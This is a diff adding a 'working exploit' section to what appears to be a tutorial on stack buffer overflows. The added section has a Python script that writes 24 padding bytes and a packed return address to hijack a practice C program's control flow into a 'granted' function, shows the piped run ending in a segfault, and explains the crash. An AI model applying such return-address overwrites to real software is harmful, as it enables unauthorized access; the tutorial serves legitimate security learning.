@@ -584,6 +584,39 @@ $ python3 print-address.py
 
 ### A working exploit
 
+The current script for printing a valid address needs to me modified in order to print the entire payload.
+Basically, just adding 24 Bytes as a prefix to get to the target address:
+```py
+import sys
+import struct
+
+padding = b"A" * 24
+address = struct.pack("<Q", 0x5555555551b1)
+
+sys.stdout.buffer.write(padding + address)
+```
+
+Then, I need a way of using the generated output and not printing it to the terminal but feeding it as input into the c program.
+This can be done using pipes.
+
+First test:
+```bash
+$ python3 payload_generator.py | ./buffer-overflow-rip
+
+Enter password: Welcome!
+zsh: done                python3 payload_generator.py |
+zsh: segmentation fault  ./buffer-overflow-rip
+```
+
+Looks like it worked!
+Though the output is not that nice, as the print statement of `Welcome!` is after the `Enter password:` prompt.
+I don't mind.
+
+This does result in `buffer-overflow-rip` failing because of a segmentation fault....
+This is the case because we forced it to jump into the `granted` function.
+When that function is done, it returns and executes the regular operations of popping the stack value into `rbp` (which now are a bunch invalid bytes).
+Then, it would pop the next value into `rip` which results in it jumping to some location it's not supposed to be.
+
 ### Getting to a error-free program shutdown
 
 ## Can I get a shell from this?
